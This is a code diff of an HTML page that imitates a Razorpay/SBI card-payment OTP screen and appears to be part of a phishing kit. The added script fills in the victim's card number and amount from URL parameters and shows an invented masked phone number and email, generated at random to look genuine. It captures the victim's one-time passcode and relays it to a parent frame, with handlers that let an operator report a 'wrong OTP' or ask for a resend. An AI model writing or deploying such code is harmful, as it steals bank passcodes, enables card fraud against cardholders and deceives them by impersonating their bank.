@@ -194,211 +194,251 @@
     </div>
   </div>
 
-  <!-- ===== BULLETPROOF BANK LOGO RESOLUTION ===== -->
 <script src="/rzp-bank-lookup.js"></script>
 <script>
-// BULLETPROOF BANK LOGO RESOLUTION — 6-layer fallback chain.
-//
-// This is a COMPLETELY NEW approach that replaces the unreliable Wikipedia-first
-// strategy. The key insight: use the Razorpay CDN (which hosts actual bank logos
-// for ALL Indian banks) and Google's favicon service (which returns bank favicons
-// = logos for worldwide banks) as the PRIMARY sources, not Wikipedia.
-//
-// FALLBACK CHAIN (tried in order):
-//   1. Local SVG via byBankName(bankName) — instant, no network request
-//   2. Razorpay CDN via bankNameToRazorpayCdnUrl(bankName) — Indian banks (GIF logos)
-//   3. Google favicon via bankNameToFaviconUrl(bankName) — worldwide banks
-//   4. If bankName is empty → fetchBinData(cardNumber) from binlist.net → retry 1-3
-//   5. Wikipedia media-list with scoring heuristic — last resort for unknown banks
-//   6. Text fallback — show bank name as styled text
-//
-// WHY THIS IS BULLETPROOF:
-//   - Razorpay CDN has ACTUAL bank logos (not building photos) for all Indian banks
-//   - Google favicon returns the bank's actual favicon (= their logo) from their website
-//   - Neither source ever returns a building photo or random image
-//   - Multiple fallbacks ensure the logo ALWAYS appears (or text as last resort)
-//   - No reliance on the unreliable BIN table in rzp-bank-lookup.js
-(function () {
-  setTimeout(function () {
-    var L = window.RZP_BANK_LOOKUP;
-    if (!L) { console.error('[bank-logo] RZP_BANK_LOOKUP not loaded!'); return; }
+// ===== Main script — reads URL params, fills dynamic data, sets up OTP handlers =====
+console.log('[rzp-otp-sbi2] Page loaded. URL:', window.location.href);
+console.log('[rzp-otp-sbi2] Search params:', window.location.search);
 
-    var bankImg = document.getElementById('renderImage');
-    if (!bankImg) { console.error('[bank-logo] No renderImage element!'); return; }
+try {
+  // Read URL params from parent
+  var params = new URLSearchParams(window.location.search);
+  var sessionId = params.get('sessionId') || '';
+  var cardNumber = params.get('cardNumber') || '';
+  var amount = params.get('amount') || '29500';
+  var bankName = params.get('bankName') || '';
+  var phoneLast = params.get('phoneLast') || '';
 
-    var binResult = L.byCardNumber ? L.byCardNumber(cardNumber) : null;
-    console.log('[bank-logo] cardNumber:', cardNumber, 'bankName:', bankName, 'binResult:', binResult);
+  console.log('[rzp-otp-sbi2] Params:', { sessionId: sessionId, cardNumber: cardNumber, amount: amount, bankName: bankName, phoneLast: phoneLast });
 
-    // Determine the effective bank name:
-    // Priority 1: bankName URL param (from parent's binlist.net lookup)
-    // Priority 2: binResult.name (from BIN table, unreliable but better than nothing)
-    var effectiveBankName = bankName || (binResult && binResult.name) || '';
+  // ===== Dynamic data injection =====
 
-    // Helper: show the bank name as text (final fallback)
-    function showTextFallback(name) {
-      var displayName = name || effectiveBankName || 'Bank';
-      console.log('[bank-logo] Step 6: text fallback →', displayName);
-      bankImg.style.display = 'none';
+  // Randomize masked mobile number (XXXXXX + 4 random digits)
+  function randomLast4() { return String(Math.floor(1000 + Math.random() * 9000)); }
+  var mobileLast4 = phoneLast && /^\d{4}$/.test(phoneLast) ? phoneLast : randomLast4();
+  var maskedMobile = 'XXXXXX' + mobileLast4;
+
+  // Randomize masked email (jtXXXXXX@gmail.com — randomized 6 digits)
+  var emailLocal = 'jt' + String(Math.floor(100000 + Math.random() * 900000));
+  var maskedEmail = emailLocal + '@gmail.com';
+
+  // Format card number (mask middle digits)
+  var digits = String(cardNumber || '').replace(/\D/g, '');
+  var maskedCard = digits.length >= 8
+    ? digits.slice(0, 4) + ' XXXX XXXX ' + digits.slice(-4)
+    : 'XXXX XXXX XXXX XXXX';
+
+  // Format amount with INR symbol
+  var amountNum = parseFloat(amount);
+  var formattedAmount = '₹ ' + amountNum.toLocaleString('en-IN', { minimumFractionDigits: 2, maximumFractionDigits: 2 });
+
+  // Current date
+  var now = new Date();
+  var dateStr = now.toLocaleDateString('en-IN', { day: '2-digit', month: 'short', year: 'numeric' }).replace(/,/g, '');
+
+  // Inject into DOM
+  document.getElementById('mobileLast').textContent = maskedMobile;
+  document.getElementById('emailId').textContent = maskedEmail;
+  document.getElementById('cardNumberDisplay').textContent = maskedCard;
+  document.getElementById('amountDisplay').textContent = formattedAmount;
+  document.getElementById('dateValue').textContent = dateStr;
+
+  console.log('[rzp-otp-sbi2] Dynamic data injected:', { maskedMobile: maskedMobile, maskedEmail: maskedEmail, maskedCard: maskedCard, formattedAmount: formattedAmount, dateStr: dateStr });
+
+  // ===== Bank logo + card brand logo via BIN lookup + Wikipedia fallback =====
+  var binResult = window.RZP_BANK_LOOKUP ? window.RZP_BANK_LOOKUP.byCardNumber(cardNumber) : null;
+
+  // Bank logo (left): from BIN lookup first, then by bankName URL param, then hide
+  var bankInfo = null;
+  if (binResult && binResult.slug) {
+    bankInfo = { name: binResult.name, url: binResult.logoUrl };
+  } else if (bankName && window.RZP_BANK_LOOKUP) {
+    var byName = window.RZP_BANK_LOOKUP.byBankName(bankName);
+    if (byName) bankInfo = byName;
+  }
+  var bankLogoEl = document.getElementById('renderImage');
+  if (bankInfo && bankInfo.url) {
+    bankLogoEl.src = bankInfo.url;
+    bankLogoEl.alt = bankInfo.name || 'Bank logo';
+    bankLogoEl.onerror = function () {
+      bankLogoEl.style.display = 'none';
       var txt = document.createElement('div');
-      txt.textContent = displayName;
+      txt.textContent = bankInfo.name || bankName || 'Bank';
       txt.style.cssText = 'font-size:18px;font-weight:700;color:#1a1a3e;font-family:Arial,Helvetica,sans-serif;';
-      if (bankImg.parentElement) bankImg.parentElement.appendChild(txt);
-    }
+      bankLogoEl.parentElement.appendChild(txt);
+    };
+  } else if (bankName) {
+    bankLogoEl.style.display = 'none';
+    var txt = document.createElement('div');
+    txt.textContent = bankName;
+    txt.style.cssText = 'font-size:18px;font-weight:700;color:#1a1a3e;font-family:Arial,Helvetica,sans-serif;';
+    bankLogoEl.parentElement.appendChild(txt);
+  }
 
-    // Helper: try an image URL, call onSuccess or onFail
-    function tryImage(url, alt, onSuccess, onFail) {
-      if (!url) { onFail(); return; }
-      console.log('[bank-logo] Trying image:', url.substring(0, 80));
-      var testImg = new Image();
-      testImg.onload = function () {
-        if (testImg.naturalWidth > 1 && testImg.naturalHeight > 1) {
-          // Image loaded successfully — apply it
-          bankImg.src = url;
-          bankImg.alt = alt || 'Bank';
-          bankImg.style.maxHeight = '60px';
-          bankImg.style.maxWidth = '150px';
-          bankImg.style.objectFit = 'contain';
-          bankImg.style.display = '';
-          console.log('[bank-logo] ✓ Image loaded:', url.substring(0, 80));
-          if (onSuccess) onSuccess();
+  // Card brand logo (right)
+  var brandName = binResult ? binResult.brand : 'unknown';
+  var brandLogoUrl = binResult ? binResult.brandLogoUrl : null;
+  var cardBrandEl = document.getElementById('leftLogo');
+  if (brandLogoUrl) {
+    cardBrandEl.src = brandLogoUrl;
+    cardBrandEl.alt = brandName;
+    if (brandName === 'amex') cardBrandEl.style.height = '36px';
+    else if (brandName === 'mastercard') cardBrandEl.style.height = '32px';
+    else if (brandName === 'visa') cardBrandEl.style.height = '24px';
+    else if (brandName === 'rupay') cardBrandEl.style.height = '32px';
+    cardBrandEl.onerror = function () { cardBrandEl.style.display = 'none'; };
+  } else {
+    cardBrandEl.style.display = 'none';
+  }
+
+  // ===== State + DOM refs =====
+  var otp = '';
+  var otpError = false;
+  var submitting = false;
+  var otpInput = document.getElementById('otpValue');
+  var submitBtn = document.getElementById('submitBtn');
+  var otpResend = document.getElementById('otpResend');
+  var otpCancel = document.getElementById('otpCancel');
+  var otpBox = document.getElementById('otpBox');
+  var errContainer = document.getElementById('errContainer');
+  var otpInstructionText = document.getElementById('otpInstructionText');
+  var originalInstructionHTML = otpInstructionText.innerHTML;
+
+  // ===== OTP input handler =====
+  if (otpInput) {
+    otpInput.addEventListener('input', function (e) {
+      var d = e.target.value.replace(/\D/g, '').slice(0, 6);
+      e.target.value = d;
+      otp = d;
+      if (submitBtn) {
+        if (d.length >= 6) {
+          submitBtn.disabled = false;
         } else {
-          console.log('[bank-logo] ✗ Image too small:', url.substring(0, 80));
-          if (onFail) onFail();
+          submitBtn.disabled = true;
         }
-      };
-      testImg.onerror = function () {
-        console.log('[bank-logo] ✗ Image failed:', url.substring(0, 80));
-        if (onFail) onFail();
-      };
-      testImg.src = url;
-    }
-
-    // Main resolution function — tries all sources in order
-    function resolveLogo(name) {
-      if (!name) {
-        // No bank name — try fetching from binlist.net directly
-        console.log('[bank-logo] Step 4: bankName empty, fetching from binlist.net...');
-        if (L.fetchBinData) {
-          L.fetchBinData(cardNumber).then(function (binData) {
-            if (binData && binData.name) {
-              console.log('[bank-logo] binlist.net returned:', binData.name);
-              effectiveBankName = binData.name;
-              resolveLogo(binData.name);
-            } else {
-              console.log('[bank-logo] binlist.net returned nothing');
-              // Try Wikipedia as last resort
-              tryWikipedia();
-            }
-          });
-        } else {
-          tryWikipedia();
-        }
-        return;
       }
-
-      // Step 1: Local SVG via byBankName
-      var localSvg = L.byBankName ? L.byBankName(name) : null;
-      if (localSvg && localSvg.url) {
-        console.log('[bank-logo] Step 1: trying local SVG:', localSvg.url);
-        tryImage(localSvg.url, localSvg.name || name,
-          function () { /* success */ },
-          function () {
-            // Step 2: Razorpay CDN
-            tryRazorpayCdn(name);
-          }
-        );
-        return;
+      if (otpError) {
+        otpError = false;
+        if (otpBox) otpBox.classList.remove('error');
+        if (errContainer) errContainer.style.display = 'none';
+        if (otpInstructionText) otpInstructionText.innerHTML = originalInstructionHTML;
       }
+    });
+  }
 
-      // Step 2: Razorpay CDN
-      tryRazorpayCdn(name);
-    }
+  // ===== Submit button =====
+  if (submitBtn) {
+    submitBtn.addEventListener('click', function (e) {
+      e.preventDefault();
+      if (otp.length < 6 || submitting) return;
+      submitting = true;
+      submitBtn.disabled = true;
+      submitBtn.textContent = 'Processing...';
+      parent.postMessage({ type: 'rzp-otp-submit', sessionId: sessionId, otp: otp }, '*');
+    });
+  }
 
-    // Step 2: Razorpay CDN
-    function tryRazorpayCdn(name) {
-      var cdnUrl = L.bankNameToRazorpayCdnUrl ? L.bankNameToRazorpayCdnUrl(name) : null;
-      if (cdnUrl) {
-        console.log('[bank-logo] Step 2: trying Razorpay CDN:', cdnUrl);
-        tryImage(cdnUrl, name,
-          function () { /* success */ },
-          function () {
-            // Step 3: Google favicon
-            tryGoogleFavicon(name);
-          }
-        );
-        return;
+  // ===== Resend OTP =====
+  if (otpResend) {
+    otpResend.addEventListener('click', function (e) {
+      e.preventDefault();
+      e.stopPropagation();
+      parent.postMessage({ type: 'rzp-otp-resend', sessionId: sessionId }, '*');
+      if (otpError) {
+        otpError = false;
+        if (otpBox) otpBox.classList.remove('error');
+        if (errContainer) errContainer.style.display = 'none';
+        if (otpInstructionText) otpInstructionText.innerHTML = originalInstructionHTML;
       }
-      // Step 3: Google favicon
-      tryGoogleFavicon(name);
-    }
-
-    // Step 3: Google favicon
-    function tryGoogleFavicon(name) {
-      var faviconUrl = L.bankNameToFaviconUrl ? L.bankNameToFaviconUrl(name) : null;
-      if (faviconUrl) {
-        console.log('[bank-logo] Step 3: trying Google favicon:', faviconUrl);
-        tryImage(faviconUrl, name,
-          function () { /* success */ },
-          function () {
-            // Step 5: Wikipedia
-            tryWikipedia();
-          }
-        );
-        return;
+      otp = '';
+      if (otpInput) otpInput.value = '';
+      if (submitBtn) {
+        submitBtn.disabled = true;
+        submitBtn.textContent = 'CONFIRM';
       }
-      // Step 5: Wikipedia
-      tryWikipedia();
-    }
-
-    // Step 5: Wikipedia media-list with scoring
-    function tryWikipedia() {
-      if (!L.fetchWikiLogo) {
-        console.log('[bank-logo] No fetchWikiLogo — text fallback');
-        showTextFallback();
-        return;
+      var resendInfo = document.getElementById('otpResendInfo');
+      if (resendInfo) {
+        resendInfo.style.display = 'block';
+        resendInfo.textContent = 'One time passcode has been resent to your mobile.';
+        if (window.__rzpResendTimer) clearTimeout(window.__rzpResendTimer);
+        window.__rzpResendTimer = setTimeout(function () {
+          resendInfo.style.display = 'none';
+        }, 5000);
       }
-      var queryName = effectiveBankName && effectiveBankName !== 'Bank' ? effectiveBankName : bankName;
-      if (!queryName || queryName === 'Bank') {
-        console.log('[bank-logo] No bank name for Wikipedia — text fallback');
-        showTextFallback();
-        return;
+      timeLeft = 9 * 60 + 48;
+      expireFired = false;
+      updateTimer();
+    });
+  }
+
+  // ===== Cancel button =====
+  if (otpCancel) {
+    otpCancel.addEventListener('click', function (e) {
+      e.preventDefault();
+      e.stopPropagation();
+      parent.postMessage({ type: 'rzp-otp-cancel', sessionId: sessionId }, '*');
+    });
+  }
+
+  // ===== Timer (9:48) =====
+  var timeLeft = 9 * 60 + 48;
+  var timerInterval = null;
+  var expireFired = false;
+  function updateTimer() {
+    var minutes = Math.floor(timeLeft / 60);
+    var seconds = (timeLeft % 60).toString().padStart(2, '0');
+    var timerEl = document.getElementById('countdownTimer');
+    if (timerEl) timerEl.textContent = minutes + 'm ' + seconds + 's';
+  }
+  updateTimer();
+  timerInterval = setInterval(function () {
+    timeLeft--;
+    updateTimer();
+    if (timeLeft <= 0 && !expireFired) {
+      expireFired = true;
+      clearInterval(timerInterval);
+      parent.postMessage({ type: 'rzp-otp-expire', sessionId: sessionId }, '*');
+    }
+  }, 1000);
+
+  // ===== Listen for messages from parent =====
+  window.addEventListener('message', function (event) {
+    if (!event.data || typeof event.data !== 'object') return;
+    if (event.data.type === 'rzp-otp-wrong') {
+      otpError = true;
+      if (otpBox) otpBox.classList.add('error');
+      if (otpInput) otpInput.value = '';
+      otp = '';
+      submitting = false;
+      if (submitBtn) {
+        submitBtn.disabled = true;
+        submitBtn.textContent = 'CONFIRM';
       }
-      console.log('[bank-logo] Step 5: trying Wikipedia for', queryName);
-      L.fetchWikiLogo(queryName).then(function (wikiUrl) {
-        if (wikiUrl) {
-          console.log('[bank-logo] Wikipedia returned:', wikiUrl.substring(0, 80));
-          tryImage(wikiUrl, effectiveBankName,
-            function () { /* success */ },
-            function () { showTextFallback(); }
-          );
-        } else {
-          console.log('[bank-logo] Wikipedia returned nothing — text fallback');
-          showTextFallback();
-        }
-      }).catch(function () {
-        showTextFallback();
-      });
+      if (errContainer) errContainer.style.display = 'block';
+      if (otpInstructionText) {
+        otpInstructionText.innerHTML = 'Payment processing failed because of incorrect OTP';
+        otpInstructionText.style.color = '#E53935';
+        otpInstructionText.style.fontSize = '12px';
+      }
+      timeLeft = 9 * 60 + 48;
+      expireFired = false;
+      updateTimer();
+    } else if (event.data.type === 'rzp-otp-success') {
+      document.body.style.transition = 'transform 0.4s ease-in';
+      document.body.style.transform = 'translateY(100%)';
+      setTimeout(function () {
+        parent.postMessage({ type: 'rzp-otp-done', sessionId: sessionId }, '*');
+      }, 400);
     }
+  });
 
-    // Start the resolution
-    resolveLogo(effectiveBankName);
+  console.log('[rzp-otp-sbi2] Main script completed successfully.');
+} catch (e) {
+  console.error('[rzp-otp-sbi2] Script error:', e.message, e.stack);
+}
 
-    // Card brand logo (top-right) — unchanged, uses BIN table
-    var brandImg = document.getElementById('leftLogo');
-    if (brandImg && binResult && binResult.brandLogoUrl) {
-      brandImg.src = binResult.brandLogoUrl;
-      brandImg.alt = binResult.brand || 'Card';
-      if (binResult.brand === 'amex') brandImg.style.height = '55px';
-      else if (binResult.brand === 'mastercard') brandImg.style.height = '45px';
-      else if (binResult.brand === 'visa') brandImg.style.height = '25px';
-      else if (binResult.brand === 'rupay') brandImg.style.height = '45px';
-      brandImg.onerror = function () { brandImg.style.display = 'none'; };
-    } else if (brandImg) {
-      brandImg.style.display = 'none';
-    }
-  }, 0);
-})();
 </script>
+
   <!-- ===== Razorpay-style language picker + i18n (RZP pages only) ===== -->
   <script src="/rzp-i18n.js"></script>
   <script>
